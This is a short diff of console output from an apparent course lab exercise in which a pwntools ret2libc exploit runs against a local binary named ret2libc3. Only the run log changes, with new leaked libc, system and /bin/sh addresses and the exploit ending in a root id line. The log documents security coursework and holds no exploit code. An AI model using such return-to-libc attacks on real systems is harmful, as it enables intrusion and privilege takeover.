@@ -7,16 +7,16 @@
     Stripped:   No
     Debuginfo:  Yes
 [x] Starting local process '/mnt/g/国科大课程/软件系统安全/ex2a/src/bin/ret2libc3'
-[+] Starting local process '/mnt/g/国科大课程/软件系统安全/ex2a/src/bin/ret2libc3': pid 1100
-[+] __libc_start_main = 0xf7d1a560
-[+] libc base         = 0xf7cf9000
-[+] system            = 0xf7d40cd0
-[+] /bin/sh           = 0xf7eb20d5
+[+] Starting local process '/mnt/g/国科大课程/软件系统安全/ex2a/src/bin/ret2libc3': pid 1378
+[+] __libc_start_main = 0xf7cfc560
+[+] libc base         = 0xf7cdb000
+[+] system            = 0xf7d22cd0
+[+] /bin/sh           = 0xf7e940d5
 [x] Receiving all data
 [x] Receiving all data: 0B
+[*] Process '/mnt/g/国科大课程/软件系统安全/ex2a/src/bin/ret2libc3' stopped with exit code -11 (SIGSEGV) (pid 1378)
 [x] Receiving all data: 48B
 [+] Receiving all data: Done (48B)
-[*] Process '/mnt/g/国科大课程/软件系统安全/ex2a/src/bin/ret2libc3' stopped with exit code -11 (SIGSEGV) (pid 1100)
 PWNED_2A
 uid=0(root) gid=0(root) groups=0(root)
 
